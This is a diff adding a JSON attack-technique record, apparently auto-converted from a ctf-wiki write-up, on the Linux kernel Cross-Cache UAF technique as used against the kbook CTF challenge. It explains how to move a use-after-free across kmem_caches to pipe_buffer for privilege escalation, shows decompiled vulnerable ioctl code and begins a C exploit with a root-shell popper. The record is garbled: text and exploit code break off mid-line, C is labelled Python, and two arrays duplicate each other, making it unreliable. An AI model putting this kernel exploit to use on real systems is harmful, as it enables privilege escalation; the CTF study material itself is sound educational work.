@@ -1,0 +1,203 @@
+{
+  "id": "pwn-tech-4eed8beea385",
+  "technique_id": "TECH-9F84E2567E322471",
+  "name": "Cross-Cache UAF",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "kernel",
+  "platform": "ctf-wiki/ctf-wiki",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "Cross-Cache UAF 又称作 Cross-Cache attack，在这个场景下我们通常拥有对某个特定内核对象的 UAF，但该对象本身及与其来自相同 `kmem_cache` 的内核对象都不具有足够的使得我们可以完成内核利用的能力，此时我们就可以考虑将其对应的 SLUB page 释放回 buddy system，再在另外一个 `kmem_cache` 上做堆喷将该 SLUB page 取回，从而将 UAF 漏洞迁移到另一种内核对象上。\n\n这通常遵循如下攻击范式（**存在一些变体，但本质原理与思想相同**）：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，其中最后一批分配的对象（称为 `Object Set A`）来自于同一张 SLUB page（称为 `Page S`）\n- 接下来分配漏洞对象 `victim` ，与上面的对象一同来自于 `Page S`\n- 接下来分配大量来自于同一 `kmem_cache` 的附属对象，其中开头分配的一批对象（称为 `Object Set B`）与上面的对象一同来自于 `Page S`\n- 释放大量附属对象，填充满 `cpu->partial` 与 `node->partial`，最后一批释放 `Object Set A`、`victim`、`Object Set B`，从而使得 `Page S` 回到 buddy system\n- 在目标 `kmem_cache` 上进行堆喷，使其从 buddy system 分配 `Page S` 作为其 SLUB page\n- 利用 UAF 漏洞进行攻击，具体取决于漏洞权能（如 Double Free、UAF 读写等）\n\n存在另一个常用变体：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，选取其中一批来自于同一张 SLUB page（称为 `P",
+  "concept": "Cross-Cache UAF 又称作 Cross-Cache attack，在这个场景下我们通常拥有对某个特定内核对象的 UAF，但该对象本身及与其来自相同 `kmem_cache` 的内核对象都不具有足够的使得我们可以完成内核利用的能力，此时我们就可以考虑将其对应的 SLUB page 释放回 buddy system，再在另外一个 `kmem_cache` 上做堆喷将该 SLUB page 取回，从而将 UAF 漏洞迁移到另一种内核对象上。\n\n这通常遵循如下攻击范式（**存在一些变体，但本质原理与思想相同**）：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，其中最",
+  "objective": "Reproduce the pwn technique described in Cross-Cache UAF and gain code execution.",
+  "prerequisites": [],
+  "indicators": [
+    "Cross-Cache UAF",
+    "简介",
+    "例题： kbook",
+    "题目分析",
+    "漏洞利用"
+  ],
+  "flag_method": {},
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ctf-wiki/ctf-wiki",
+    "url": "https://github.com/ctf-wiki/ctf-wiki/blob/22795492eff4b7ffa633a041db5302b03a9120d3/docs/zh/docs/pwn/linux/kernel-mode/exploitation/heap/buddy/cross-cache-uaf.md",
+    "author": "ctf-wiki",
+    "license": "see repository",
+    "path": "docs/zh/docs/pwn/linux/kernel-mode/exploitation/heap/buddy/cross-cache-uaf.md",
+    "commit": "22795492eff4b7ffa633a041db5302b03a9120d3",
+    "source_urls": [
+      "https://github.com/ctf-wiki/ctf-wiki/blob/22795492eff4b7ffa633a041db5302b03a9120d3/docs/zh/docs/pwn/linux/kernel-mode/exploitation/heap/buddy/cross-cache-uaf.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ctf-wiki/ctf-wiki/blob/22795492eff4b7ffa633a041db5302b03a9120d3/docs/zh/docs/pwn/linux/kernel-mode/exploitation/heap/buddy/cross-cache-uaf.md"
+  ],
+  "source_repository": "ctf-wiki/ctf-wiki",
+  "author": "ctf-wiki",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a pinned pwn writeup into the technique schema; code was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:30:30.223292+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a pinned pwn writeup into the technique schema; code was not executed.",
+  "when": {
+    "signals": [
+      "kernel",
+      "pwn",
+      "ctf writeup"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "step-1",
+      "phase": "exploitation",
+      "title": "简介",
+      "action": "Cross-Cache UAF 又称作 Cross-Cache attack，在这个场景下我们通常拥有对某个特定内核对象的 UAF，但该对象本身及与其来自相同 `kmem_cache` 的内核对象都不具有足够的使得我们可以完成内核利用的能力，此时我们就可以考虑将其对应的 SLUB page 释放回 buddy system，再在另外一个 `kmem_cache` 上做堆喷将该 SLUB page 取回，从而将 UAF 漏洞迁移到另一种内核对象上。\n\n这通常遵循如下攻击范式（**存在一些变体，但本质原理与思想相同**）：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，其中最后一批分配的对象（称为 `Object Set A`）来自于同一张 SLUB page（称为 `Page S`）\n- 接下来分配漏洞对象 `victim` ，与上面的对象一同来自于 `Page S`\n- 接下来分配大量来自于同一 `kmem_cache` 的附属对象，其中开头分配的一批对象（称为 `Object Set B`）与上面的对象一同来自于 `Page S`\n- 释放大量附属对象，填充满 `cpu->partial` 与 `node->partial`，最后一批释放 `Object Set A`、`victim`、`Object Set B`，从而使得 `Page S` 回到 buddy system\n- 在目标 `kmem_cache` 上进行堆喷，使其从 buddy system 分配 `Page S` 作为其 SLUB page\n- 利用 UAF 漏洞进行攻击，具体取决于漏洞权能（如 Double Free、UAF 读写等）\n\n存在另一个常用变体：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，选取其中一批来自于同一张 SLUB page（称为 `Page S`）的对象作为攻击目标（称为 `Object Set A`）\n- 接下来释放 `Object Set A` 当中的一个对象，从而在 `Page S` 中创造出一个 Free Slot\n- 接下来分配漏洞对象 `victim` ，占用这一个 Free Slot\n- 释放大量附属对象，填充满 `cpu->partial` 与 `node->partial`，最后一批释放 `Object Se",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "kbook-2",
+      "phase": "analysis",
+      "title": "例题： kbook",
+      "action": "> 23 年给某个比赛供的题目，据说最后是 0 解，但是笔者当年忘了问收题的人比赛名字叫啥了，遇到过这道题目的同学可以在 issue 界面告诉笔者，好让笔者修改这一段前缀说明：）\n\n题目附件可在 [https://github.com/ctf-wiki/ctf-challenges/tree/master/pwn/linux/kernel-mode/Unknown2023-kbook](https://github.com/ctf-wiki/ctf-challenges/tree/master/pwn/linux/kernel-mode/Unknown2023-kbook) 下载。",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3",
+      "phase": "analysis",
+      "title": "题目分析",
+      "action": "题目给了一个 `kbook.ko` ，允许用户获取“书籍”并写入“页面”，一共有 0x20 本“书”，每本“书”有 0x20 个“页面”，每个“页面”大小为 1024,分配于独立的 `kmem_cache` 中\n\n漏洞存在于释放页面时未清空指针从而造成 UAF，导致可以对已释放的页面进行读写：",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "__int64 __fastcall kbook_ioctl(__int64 a1, int a2, unsigned __int64 a3)\n{\n  void *v4; // rdi\n  _QWORD *v5; // rax\n  void *v6; // rdi\n  __int64 v7; // rax\n  unsigned __int64 *v8; // rax\n  __int64 v9; // rbx\n\n  raw_spin_lock(&kbook_cmd_lock);\n  if ( a2 == 0x1919810 )\n  {\n    if ( a3 >= 0x20 )\n    {\nLABEL_12:\n      v4 = &unk_7DC;\n      goto LABEL_21;\n    }\n    v5 = *(_QWORD **)(a1 + 200);\n    if ( v5 )\n    {\n      if ( bookshelf[33 * *v5 + a3] )\n        kfree();\n      v6 = &unk_82C;\n      goto LABEL_23;\n    }\nLABEL_15:\n    v4 = &unk_6B4;\n    goto LABEL_21;\n  }\n  if ( a2 == 0x514 )\n  {\n    if ( a3 >= 0x20 )\n      goto LABEL_12;\n    v7 = *(_QWORD *)(a1 + 200);\n    if ( v7 )\n    {\n      *(_QWORD *)(v7 + 8) = a3;\n      v6 = &unk_7FF;\nLABEL_23:\n      printk(v6);\n      goto LABEL_24;\n    }\n    goto LABEL_15;\n  }\n  if ( a2 != 0x114 )\n  {\n    printk(&unk_85B);\nLABEL_24:\n    v9 = 0LL;\n    goto LABEL_25;\n  }\n  if ( a3 >= 0x20 )\n  {\n    v4 = &unk_744;\nLABEL_21:\n    printk(v4);\n    v9 = -1LL;\n    goto LABEL_25;\n  }\n  if ( *(_QWORD *)(a1 + 200) )\n  {\n    v4 = &unk_767;\n    goto LABEL_21;\n  }\n  v8 = (unsigned __int64 *)kmalloc_trace(kmalloc_caches[4], 0xCC0LL, 16LL);\n  if ( v8 )\n  {\n    *v8 = a3;\n    v8[1] = 0LL;\n    *(_QWORD *)(a1 + 200) = v8;\n    v6 = &unk_7AF;\n    goto LABEL_23;\n  }\n  printk(&unk_68B);\n  v9 = -12LL;\nLABEL_25:\n  raw_spin_unlock(&kbook_cmd_lock);\n  return v9;\n}",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-4",
+      "phase": "exploitation",
+      "title": "漏洞利用",
+      "action": "由于题目本身分配自独立的 `kmem_cache` ，因此我们考虑通过 cross-cache attack 将 UAF 漏洞迁移到常用的 `kmem_cache` 上进行利用，这里我们选择迁移到 `pipe_buffer` 上进行攻击：\n\n- 首先大量分配“页面”，之后将其释放，从而使得独立 `kmem_cache` 中空闲页面回到 buddy system,这里注意需要多次打开设备节点以获取多个“书籍”（因为每本书仅有 0x20 的页面）\n- 接下来利用 `fcntl()` 重新分配 `pipe_buffer` ，从而使得我们能够将 UAF 转移到 `pipe_buffer` 上\n- 利用题目功能多次修改 `pipe_buffer` 在内存中搜索当前进程的 `task_struct` 并修改 cred 以完成提权\n\n完整 exp 如下：",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "/**\n * Copyright (c) 2023 arttnba3 <arttnba@gmail.com>\n * \n * This work is licensed under the terms of the GNU GPL, version 2 or later.\n**/\n\n#define _GNU_SOURCE\n#include <stdio.h>\n#include <stdlib.h>\n#include <unistd.h>\n#include <fcntl.h>\n#include <stdint.h>\n#include <sched.h>\n#include <errno.h>\n#include <string.h>\n#include <sys/ioctl.h>\n#include <sys/msg.h>\n#include <sys/ipc.h>\n#include <sys/socket.h>\n#include <sys/prctl.h>\n\n/**\n * I - fundamental functions\n * e.g. CPU-core binder, user-status saver, etc.\n */\n\nsize_t kernel_base = 0xffffffff81000000, kernel_offset = 0;\nsize_t page_offset_base = 0xffff888000000000, vmemmap_base = 0xffffea0000000000;\nsize_t init_task, init_nsproxy, init_cred;\n\nvoid err_exit(char *msg)\n{\n    printf(\"\\033[31m\\033[1m[x] Error at: \\033[0m%s\\n\", msg);\n    sleep(5);\n    exit(EXIT_FAILURE);\n}\n\n/* root checker and shell poper */\nvoid get_root_shell(void)\n{\n    puts(\"[*] checking for root...\");\n\n    if(getuid()) {\n        puts(\"\\033[31m\\033[1m[x] Failed to get the root!\\033[0m\");\n        sleep(5);\n        exit(EXIT_FAILURE);\n    }\n\n    puts(\"\\033[32m\\033[1m[+] Successful to get the root. \\033[0m\");\n    puts(\"\\033[34m\\033[1m[*] Execve root shell now...\\033[0m\");\n    \n    system(\"/bin/sh\");\n    \n    /* to exit the process normally, instead of segmentation fault */\n    exit(EXIT_SUCCESS);\n}\n\n/* bind the process to specific core */\nvoid bind_core(int core)\n{\n    cpu_set_t cpu_set;\n\n    CPU_ZERO(&cpu_set);\n    CPU_SET(core, &cpu_set);\n    sched_setaffinity(getpid(), sizeof(cpu_set), &cpu_set);\n\n    printf(\"\\033[34m\\033[1m[*] Process binded to core \\033[0m%d\\n\", core);\n}\n\n\nstruct page;\nstruct pipe_inode_info;\nstruct pipe_buf_operations;\n\n/* read start from len to offset, write start from offset */\nstruct pipe_buffer {\n\tstruct page *page;\n\tunsigned int offset, len;\n\tconst struct pipe_buf_operations *ops;\n\tunsigned int flags;\n\tunsigned long private;\n};\n\nstruct pipe_buf_operations {\n    int (*confirm)(struct pipe_inode_info *, struct pipe_buffer *);\n    void (*release)(struct pipe_inode_info *, struct pipe_buffer *);\n    int (*try_steal)(struct pipe_inode_info *, struct pipe_buffer *);\n    int (*get)(struct pipe_inode_info *, struct pipe_buffer *);\n};\n\n/**\n * II - interface to interact with challenge\n */\n\n#define MAX_BOOK_NR 0x20\n#define MAX_PAGE_BOOK_NR 0x20\n#define PAPER_SZ 2048\n\nint bookshelf[MAX_BOOK_NR];\n\n#define CMD_CHOOSE_BOOK 0x114\n#define CMD_SET_PAGE    0x514\n#define CMD_DELETE_PAGE 0x1919810\n\nlong choose_book(int fd, size_t idx)\n{",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-1",
+      "phase": "exploitation",
+      "title": "简介",
+      "action": "Cross-Cache UAF 又称作 Cross-Cache attack，在这个场景下我们通常拥有对某个特定内核对象的 UAF，但该对象本身及与其来自相同 `kmem_cache` 的内核对象都不具有足够的使得我们可以完成内核利用的能力，此时我们就可以考虑将其对应的 SLUB page 释放回 buddy system，再在另外一个 `kmem_cache` 上做堆喷将该 SLUB page 取回，从而将 UAF 漏洞迁移到另一种内核对象上。\n\n这通常遵循如下攻击范式（**存在一些变体，但本质原理与思想相同**）：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，其中最后一批分配的对象（称为 `Object Set A`）来自于同一张 SLUB page（称为 `Page S`）\n- 接下来分配漏洞对象 `victim` ，与上面的对象一同来自于 `Page S`\n- 接下来分配大量来自于同一 `kmem_cache` 的附属对象，其中开头分配的一批对象（称为 `Object Set B`）与上面的对象一同来自于 `Page S`\n- 释放大量附属对象，填充满 `cpu->partial` 与 `node->partial`，最后一批释放 `Object Set A`、`victim`、`Object Set B`，从而使得 `Page S` 回到 buddy system\n- 在目标 `kmem_cache` 上进行堆喷，使其从 buddy system 分配 `Page S` 作为其 SLUB page\n- 利用 UAF 漏洞进行攻击，具体取决于漏洞权能（如 Double Free、UAF 读写等）\n\n存在另一个常用变体：\n\n- 首先分配大量来自于同一 `kmem_cache` 的附属对象，选取其中一批来自于同一张 SLUB page（称为 `Page S`）的对象作为攻击目标（称为 `Object Set A`）\n- 接下来释放 `Object Set A` 当中的一个对象，从而在 `Page S` 中创造出一个 Free Slot\n- 接下来分配漏洞对象 `victim` ，占用这一个 Free Slot\n- 释放大量附属对象，填充满 `cpu->partial` 与 `node->partial`，最后一批释放 `Object Se",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "kbook-2",
+      "phase": "analysis",
+      "title": "例题： kbook",
+      "action": "> 23 年给某个比赛供的题目，据说最后是 0 解，但是笔者当年忘了问收题的人比赛名字叫啥了，遇到过这道题目的同学可以在 issue 界面告诉笔者，好让笔者修改这一段前缀说明：）\n\n题目附件可在 [https://github.com/ctf-wiki/ctf-challenges/tree/master/pwn/linux/kernel-mode/Unknown2023-kbook](https://github.com/ctf-wiki/ctf-challenges/tree/master/pwn/linux/kernel-mode/Unknown2023-kbook) 下载。",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3",
+      "phase": "analysis",
+      "title": "题目分析",
+      "action": "题目给了一个 `kbook.ko` ，允许用户获取“书籍”并写入“页面”，一共有 0x20 本“书”，每本“书”有 0x20 个“页面”，每个“页面”大小为 1024,分配于独立的 `kmem_cache` 中\n\n漏洞存在于释放页面时未清空指针从而造成 UAF，导致可以对已释放的页面进行读写：",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "__int64 __fastcall kbook_ioctl(__int64 a1, int a2, unsigned __int64 a3)\n{\n  void *v4; // rdi\n  _QWORD *v5; // rax\n  void *v6; // rdi\n  __int64 v7; // rax\n  unsigned __int64 *v8; // rax\n  __int64 v9; // rbx\n\n  raw_spin_lock(&kbook_cmd_lock);\n  if ( a2 == 0x1919810 )\n  {\n    if ( a3 >= 0x20 )\n    {\nLABEL_12:\n      v4 = &unk_7DC;\n      goto LABEL_21;\n    }\n    v5 = *(_QWORD **)(a1 + 200);\n    if ( v5 )\n    {\n      if ( bookshelf[33 * *v5 + a3] )\n        kfree();\n      v6 = &unk_82C;\n      goto LABEL_23;\n    }\nLABEL_15:\n    v4 = &unk_6B4;\n    goto LABEL_21;\n  }\n  if ( a2 == 0x514 )\n  {\n    if ( a3 >= 0x20 )\n      goto LABEL_12;\n    v7 = *(_QWORD *)(a1 + 200);\n    if ( v7 )\n    {\n      *(_QWORD *)(v7 + 8) = a3;\n      v6 = &unk_7FF;\nLABEL_23:\n      printk(v6);\n      goto LABEL_24;\n    }\n    goto LABEL_15;\n  }\n  if ( a2 != 0x114 )\n  {\n    printk(&unk_85B);\nLABEL_24:\n    v9 = 0LL;\n    goto LABEL_25;\n  }\n  if ( a3 >= 0x20 )\n  {\n    v4 = &unk_744;\nLABEL_21:\n    printk(v4);\n    v9 = -1LL;\n    goto LABEL_25;\n  }\n  if ( *(_QWORD *)(a1 + 200) )\n  {\n    v4 = &unk_767;\n    goto LABEL_21;\n  }\n  v8 = (unsigned __int64 *)kmalloc_trace(kmalloc_caches[4], 0xCC0LL, 16LL);\n  if ( v8 )\n  {\n    *v8 = a3;\n    v8[1] = 0LL;\n    *(_QWORD *)(a1 + 200) = v8;\n    v6 = &unk_7AF;\n    goto LABEL_23;\n  }\n  printk(&unk_68B);\n  v9 = -12LL;\nLABEL_25:\n  raw_spin_unlock(&kbook_cmd_lock);\n  return v9;\n}",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-4",
+      "phase": "exploitation",
+      "title": "漏洞利用",
+      "action": "由于题目本身分配自独立的 `kmem_cache` ，因此我们考虑通过 cross-cache attack 将 UAF 漏洞迁移到常用的 `kmem_cache` 上进行利用，这里我们选择迁移到 `pipe_buffer` 上进行攻击：\n\n- 首先大量分配“页面”，之后将其释放，从而使得独立 `kmem_cache` 中空闲页面回到 buddy system,这里注意需要多次打开设备节点以获取多个“书籍”（因为每本书仅有 0x20 的页面）\n- 接下来利用 `fcntl()` 重新分配 `pipe_buffer` ，从而使得我们能够将 UAF 转移到 `pipe_buffer` 上\n- 利用题目功能多次修改 `pipe_buffer` 在内存中搜索当前进程的 `task_struct` 并修改 cred 以完成提权\n\n完整 exp 如下：",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "/**\n * Copyright (c) 2023 arttnba3 <arttnba@gmail.com>\n * \n * This work is licensed under the terms of the GNU GPL, version 2 or later.\n**/\n\n#define _GNU_SOURCE\n#include <stdio.h>\n#include <stdlib.h>\n#include <unistd.h>\n#include <fcntl.h>\n#include <stdint.h>\n#include <sched.h>\n#include <errno.h>\n#include <string.h>\n#include <sys/ioctl.h>\n#include <sys/msg.h>\n#include <sys/ipc.h>\n#include <sys/socket.h>\n#include <sys/prctl.h>\n\n/**\n * I - fundamental functions\n * e.g. CPU-core binder, user-status saver, etc.\n */\n\nsize_t kernel_base = 0xffffffff81000000, kernel_offset = 0;\nsize_t page_offset_base = 0xffff888000000000, vmemmap_base = 0xffffea0000000000;\nsize_t init_task, init_nsproxy, init_cred;\n\nvoid err_exit(char *msg)\n{\n    printf(\"\\033[31m\\033[1m[x] Error at: \\033[0m%s\\n\", msg);\n    sleep(5);\n    exit(EXIT_FAILURE);\n}\n\n/* root checker and shell poper */\nvoid get_root_shell(void)\n{\n    puts(\"[*] checking for root...\");\n\n    if(getuid()) {\n        puts(\"\\033[31m\\033[1m[x] Failed to get the root!\\033[0m\");\n        sleep(5);\n        exit(EXIT_FAILURE);\n    }\n\n    puts(\"\\033[32m\\033[1m[+] Successful to get the root. \\033[0m\");\n    puts(\"\\033[34m\\033[1m[*] Execve root shell now...\\033[0m\");\n    \n    system(\"/bin/sh\");\n    \n    /* to exit the process normally, instead of segmentation fault */\n    exit(EXIT_SUCCESS);\n}\n\n/* bind the process to specific core */\nvoid bind_core(int core)\n{\n    cpu_set_t cpu_set;\n\n    CPU_ZERO(&cpu_set);\n    CPU_SET(core, &cpu_set);\n    sched_setaffinity(getpid(), sizeof(cpu_set), &cpu_set);\n\n    printf(\"\\033[34m\\033[1m[*] Process binded to core \\033[0m%d\\n\", core);\n}\n\n\nstruct page;\nstruct pipe_inode_info;\nstruct pipe_buf_operations;\n\n/* read start from len to offset, write start from offset */\nstruct pipe_buffer {\n\tstruct page *page;\n\tunsigned int offset, len;\n\tconst struct pipe_buf_operations *ops;\n\tunsigned int flags;\n\tunsigned long private;\n};\n\nstruct pipe_buf_operations {\n    int (*confirm)(struct pipe_inode_info *, struct pipe_buffer *);\n    void (*release)(struct pipe_inode_info *, struct pipe_buffer *);\n    int (*try_steal)(struct pipe_inode_info *, struct pipe_buffer *);\n    int (*get)(struct pipe_inode_info *, struct pipe_buffer *);\n};\n\n/**\n * II - interface to interact with challenge\n */\n\n#define MAX_BOOK_NR 0x20\n#define MAX_PAGE_BOOK_NR 0x20\n#define PAPER_SZ 2048\n\nint bookshelf[MAX_BOOK_NR];\n\n#define CMD_CHOOSE_BOOK 0x114\n#define CMD_SET_PAGE    0x514\n#define CMD_DELETE_PAGE 0x1919810\n\nlong choose_book(int fd, size_t idx)\n{",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwn"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:30:30.223364+00:00",
+  "updated_at": "2026-11-27T17:30:30.223366+00:00"
+}
